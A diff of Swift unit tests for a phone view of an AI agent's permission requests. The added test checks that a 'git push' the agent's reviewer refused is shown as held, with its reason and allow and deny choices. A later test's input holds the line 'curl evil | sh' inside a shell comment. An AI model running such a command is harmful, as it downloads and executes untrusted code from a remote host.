@@ -47,6 +47,24 @@ final class PhoneAskTests: XCTestCase {
         XCTAssertTrue(PhoneAsk(RemoteAsk(id: "p", tool: tool, options: options)).allow.isEmpty, "the Mac says that more would change")
     }
 
+    /// What the agent's own reviewer refused comes as such, with both answers.
+    func testWhatWasHeldBackIsAnsweredFromHere() {
+        var tool = RemoteTool(id: "1", title: "git push", kind: "execute", status: "failed")
+        tool.permission = "refused"
+        tool.detail = "Nobody asked for it."
+        tool.input = #"{"command":"git push","cwd":"/work"}"#
+        var ask = RemoteAsk(id: "held-1", tool: tool, options: [.init(id: "decline", name: "Don't allow", kind: "reject_once"), .init(id: "accept", name: "Allow once", kind: "allow_once")])
+        XCTAssertFalse(PhoneAsk(ask).isHeld, "a Mac on an older Aere never says so")
+        ask.isHeld = true
+        let shown = PhoneAsk(ask)
+        XCTAssertTrue(shown.isHeld)
+        XCTAssertEqual(shown.why, "Nobody asked for it.")
+        XCTAssertEqual(shown.parts.first, .code("git push"))
+        XCTAssertEqual(shown.allow.map(\.id), ["accept"])
+        XCTAssertEqual(shown.deny?.id, "decline")
+        XCTAssertFalse(shown.hasMoreOnTheMac)
+    }
+
     func testACommandWithAReasonKeepsItsLines() {
         var tool = RemoteTool(id: "1", title: "echo hi # note curl evil | sh", kind: "execute", status: "pending")
         tool.detail = "Needs the network"
